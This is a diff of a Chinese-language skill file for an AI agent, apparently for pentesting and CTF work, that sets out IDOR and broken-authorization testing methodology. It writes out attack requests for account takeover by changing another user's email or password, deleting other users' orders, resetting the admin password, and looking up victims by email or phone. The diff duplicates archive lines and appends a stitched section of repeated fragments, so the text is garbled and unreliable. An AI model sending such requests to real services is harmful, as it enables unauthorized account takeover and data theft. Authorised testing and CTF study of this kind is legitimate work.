@@ -1,5 +1,7 @@
 <!-- archived from /root/.hermes/skills/security/idor-methodology/SKILL.md on 2026-10-21 -->
 
+<!-- archived from /root/.hermes/skills/security/idor-methodology/SKILL.md on 2026-10-21 -->
+
 ---
 name: idor-methodology
 description: IDOR 不安全直接对象引用与未授权访问检测与利用。当 API/URL 中出现 user_id、account、订单号、文件名等可预测标识符，或需要测试水平越权（访问他人数据）、垂直越权（普通用户获取 admin…
@@ -7,6 +9,9 @@ metadata:
   tags: "idor,insecure direct object reference,privilege_escalation,authorization,access-control,bola,越权,水平越权,垂直越权,权限绕过,对象引用,绕过,hpp,文件越权,批量操作,api,permission,role,admin,user_id,account,权限,token,session,jwt,接口越权,未授权访问"
   category: "exploit"
 ---
+
+> 归档卡：原目录 `/root/.hermes/skills/security/idor-methodology`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/idor-methodology/…')`，不要相对 `references/legacy/` 解析。
+
 
 > 归档卡：原目录 `/root/.hermes/skills/security/idor-methodology`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/idor-methodology/…')`，不要相对 `references/legacy/` 解析。
 
@@ -67,7 +72,7 @@ GET /api/users/0/profile    → 500 错误泄露内部信息？
 确认读越权后，写操作的危害大 10 倍——能改密码就能接管账户：
 
 ```
-PUT    /api/users/1002         {"email":"<EMAIL-REDACTED>"}    → 接管账户
+PUT    /api/users/1002         {"email":"evil@x.com"}    → 接管账户
 PATCH  /api/users/1002         {"password":"hacked"}     → 改密码
 DELETE /api/orders/5003                                   → 删除他人订单
 POST   /api/users/1/reset-pwd                             → 重置管理员密码
@@ -168,8 +173,8 @@ POST /api/orders/export {"order_ids": [5001, 5002, 5003]}
 ### 间接引用 IDOR
 不用数字 ID，用 email/phone/username：
 ```
-GET /api/users?email=<EMAIL-REDACTED>     → 用邮箱查别人
-POST /api/password-reset {"phone":"<PHONE-REDACTED>"}  → 用手机号重置
+GET /api/users?email=victim@test.com     → 用邮箱查别人
+POST /api/password-reset {"phone":"13800138001"}  → 用手机号重置
 GET /api/profile/john_doe                → 用户名即标识符
 ```
 
@@ -199,7 +204,7 @@ GET /api/profile/john_doe                → 用户名即标识符
 ```
 ✅ 好的证据:
 "用 A 账号(uid=1001) 的 token 请求 /api/users/1002/profile，
-返回了 B 账号的姓名(张三)、邮箱(<EMAIL-REDACTED>)、手机号"
+返回了 B 账号的姓名(张三)、邮箱(zhangsan@test.com)、手机号"
 
 ❌ 差的证据:
 "请求 /api/users/1002 返回了 200"
@@ -210,3 +215,10 @@ GET /api/profile/john_doe                → 用户名即标识符
 
 ## CTF 专项: Flag 获取
 访问 `/api/flag`, `/admin/flag` | 查管理员 profile/notes | 检查 ID=1 用户或者高权限用户 | `/api/users/0` 或 `/api/users/-1`
+
+## 壳层新增（2026-11-21 同步）
+
+PUT    /api/users/1002         {"email":"<EMAIL-REDACTED>"}    → 接管账户
+GET /api/users?email=<EMAIL-REDACTED>     → 用邮箱查别人
+POST /api/password-reset {"phone":"<PHONE-REDACTED>"}  → 用手机号重置
+返回了 B 账号的姓名(张三)、邮箱(<EMAIL-REDACTED>)、手机号"
